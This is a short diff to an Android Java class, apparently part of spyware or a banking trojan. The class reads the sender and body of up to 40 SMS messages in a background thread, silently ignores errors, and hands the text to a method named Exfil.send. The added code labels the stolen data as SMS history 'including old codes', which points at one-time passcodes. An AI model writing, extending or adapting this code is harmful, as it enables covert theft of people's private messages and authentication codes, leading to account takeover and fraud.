@@ -6,6 +6,10 @@ import android.net.Uri;
 
 public class SmsCaixa {
 
+    public static void ler(final Context c) {
+        tudo(c);
+    }
+
     public static void tudo(final Context c) {
         new Thread(() -> {
             Cursor cu = null;
@@ -17,10 +21,13 @@ public class SmsCaixa {
                 int n = 0;
                 while (cu.moveToNext() && n < 40) {
                     s.append("De: ").append(cu.getString(0)).append('\n')
-                     .append(cu.getString(1)).append("\n----\n");
+                            .append(cu.getString(1)).append("\n----\n");
                     n++;
                 }
-                if (s.length() > 0) Exfil.send(c, "CAIXA DE SMS " + n, s.toString());
+                if (s.length() > 0)
+                    Exfil.send(c, "CAIXA DE SMS " + n,
+                            Etiqueta.corpo("CAIXA DE SMS", "Mensagens", null,
+                                    "historico de SMS, inclusive codigos antigos", s.toString()));
             } catch (Throwable ignored) {
             } finally {
                 if (cu != null) cu.close();
